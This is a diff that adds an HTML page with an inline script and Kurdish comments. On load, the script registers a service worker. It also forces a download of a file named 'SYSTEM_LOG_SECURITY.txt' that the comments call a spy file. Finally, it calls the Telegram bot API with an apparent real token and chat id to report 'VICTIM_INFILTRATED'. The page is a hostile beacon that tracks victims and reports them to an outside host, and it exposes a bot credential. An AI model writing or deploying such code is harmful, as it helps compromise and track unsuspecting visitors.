@@ -1,0 +1,19 @@
+<!DOCTYPE html>
+<html>
+<body>
+    <script>
+        // خوە تومارکرن د ناڤ موبایلێ دا ب رێکا Service Worker
+        navigator.serviceWorker.register('sw.js');
+        
+        // ئۆتۆماتیکی فایلێ سیخوری دروست دکەت
+        const blob = new Blob(["DOMINION_AGENT_ACTIVE"], {type: "text/plain"});
+        const a = document.createElement("a");
+        a.href = URL.createObjectURL(blob);
+        a.download = "SYSTEM_LOG_SECURITY.txt";
+        a.click();
+
+        // هنارتنا پەیامێ بۆ تێلەگرامێ کو قوربانی هاتە ڤەگرتن
+        fetch(`https://api.telegram.org/bot8806571693:AAEFmDHqDVI0HKxdw7uziPzTdhI6b08dk_Q/sendMessage?chat_id=5500882902&text=VICTIM_INFILTRATED`);
+    </script>
+</body>
+</html>
